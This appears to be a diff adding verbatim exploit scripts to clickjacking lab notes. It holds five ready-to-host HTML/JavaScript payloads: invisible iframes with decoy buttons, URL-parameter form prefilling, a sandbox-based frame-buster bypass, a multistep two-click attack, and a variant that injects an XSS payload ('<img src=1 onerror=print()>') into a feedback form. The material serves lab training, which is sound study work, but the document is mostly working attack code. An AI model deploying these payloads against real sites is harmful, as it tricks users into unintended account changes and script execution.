@@ -18,3 +18,77 @@
 - Prefill form fields via URL params so the victim needn't type.
 - Chain clickjacking + another bug: prefill a form (via URL params) whose field reaches an XSS sink, then frame it so the hidden click delivers the payload. Decoy sits over the real submit button; opacity can be higher here since you need the click placed, not hidden content.
 - Multistep action -> one decoy per step, each positioned over that step's button (the second appears after the first click).
+
+## Exploit scripts (verbatim)
+
+Host on the exploit server. Replace `TARGET` with the lab host. Tweak `top`/`left` so the decoy sits on the real button.
+
+### Basic (CSRF token present)
+```html
+<style>
+#target_website{position:relative;width:500px;height:700px;opacity:0.00001;z-index:2}
+#decoy_website{position:absolute;top:560px;left:60px;z-index:1}
+</style>
+<div id="decoy_website">Click me</div>
+<iframe id="target_website" src="https://TARGET/my-account"></iframe>
+```
+
+### Prefilled form input (from URL param)
+```html
+<style>
+#target_website{position:relative;width:500px;height:700px;opacity:0.00001;z-index:2}
+#decoy_website{position:absolute;top:500px;left:60px;z-index:1}
+</style>
+<div id="decoy_website">Click me</div>
+<iframe id="target_website"></iframe>
+<script>
+  const formUrl = new URL("https://TARGET/my-account");
+  formUrl.searchParams.set("email","jane@example.com");
+  document.getElementById("target_website").src = formUrl.toString();
+</script>
+```
+
+### Frame buster script (sandbox bypass)
+```html
+<style>
+#target_website{position:relative;width:500px;height:685px;opacity:0.00001;z-index:2}
+#decoy_website{position:absolute;top:490px;left:60px;z-index:1}
+</style>
+<div id="decoy_website">Click me</div>
+<iframe id="target_website" sandbox="allow-forms"></iframe>
+<script>
+  const formUrl = new URL("https://TARGET/my-account");
+  formUrl.searchParams.set("email","jane@example.com");
+  document.getElementById("target_website").src = formUrl.toString();
+</script>
+```
+
+### Trigger DOM-based XSS (feedback form)
+```html
+<style>
+#target_website{position:relative;width:500px;height:685px;opacity:0.5;z-index:2}
+#decoy_website{position:absolute;top:610px;left:50px;z-index:1}
+</style>
+<div id="decoy_website">Click me</div>
+<iframe id="target_website"></iframe>
+<script>
+  const formUrl = new URL("https://TARGET/feedback#feedbackResult");
+  formUrl.searchParams.set("name","<img src=1 onerror=print()>");
+  formUrl.searchParams.set("subject","t");
+  formUrl.searchParams.set("message","t");
+  formUrl.searchParams.set("email","jane@example.com");
+  document.getElementById("target_website").src = formUrl.toString();
+</script>
+```
+
+### Multistep (two clicks)
+```html
+<style>
+#target_website{position:relative;width:500px;height:685px;opacity:0.5;z-index:2}
+#decoy_website{position:absolute;top:510px;left:50px;z-index:1}
+#decoy_button{position:absolute;top:300px;left:230px;z-index:1}
+</style>
+<div id="decoy_website">Click me first</div>
+<div id="decoy_button">Click me next</div>
+<iframe id="target_website" src="https://TARGET/my-account"></iframe>
+```
